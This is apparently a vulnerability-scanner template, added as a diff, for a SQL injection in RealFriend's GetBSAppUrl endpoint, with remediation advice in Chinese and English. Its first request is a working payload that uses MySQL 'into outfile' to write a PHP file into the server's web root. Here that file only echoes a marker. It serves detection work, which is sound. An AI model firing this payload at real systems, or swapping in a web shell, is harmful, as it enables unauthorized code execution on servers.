@@ -1,0 +1,65 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-ruiyou-getbsappurl-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/index.php?s=/Agent/GetBSAppUrl/AppID/'')%3bselect+0x3c3f706870206563686f20227473376633613963326538623164347036223b3f3e+into+outfile+%27C%3A%5CProgram+Files+%28x86%29%5CRealFriend%5CRap+Server%5CWebRoot%5Ctsconv9c2e8b.php%27%23/123'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "AppID 参数注入，用 into outfile 写入仅回显标记的 PHP 探针"
+    ExecuteCondition: ""
+  - Method: GET
+    Url: "/tsconv9c2e8b.php"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取 PHP 探针验证文件被解析执行"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '9.8'
+Fingerprint: 瑞友应用虚拟化
+Lang:
+  - php
+Tags:
+  - rce
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 瑞友应用虚拟化系统 GetBSAppUrl SQL注入漏洞
+    Description: |
+      瑞友应用虚拟化系统 GetBSAppUrl 方法的 AppID 参数存在 SQL 注入，MySQL into outfile 可向固定 WebRoot 路径写入文件。
+      判定依据：探测版仅写入一个只 echo 固定标记的 PHP 文件并回取验证，第二步命中才判定漏洞，探针不执行任何系统命令。
+      已知边界：默认安装路径为 C:\Program Files (x86)\RealFriend\Rap Server\WebRoot，自定义路径或 secure_file_priv 限制时不命中。
+    Solution: |
+      对 AppID 参数做参数化改造；MySQL 账号回收 FILE 权限；升级官方补丁。
+  en:
+    Name: RealFriend GetBSAppUrl SQL Injection
+    Description: |
+      The AppID parameter of GetBSAppUrl is injectable; MySQL into outfile writes to the fixed WebRoot. Detection: the probe writes a PHP file that only echoes a marker and fetches it back; step 2 must hit.
+      Known limits: custom install paths or secure_file_priv prevent hits.
+    Solution: |
+      Parameterize AppID; revoke MySQL FILE privilege; apply patches.
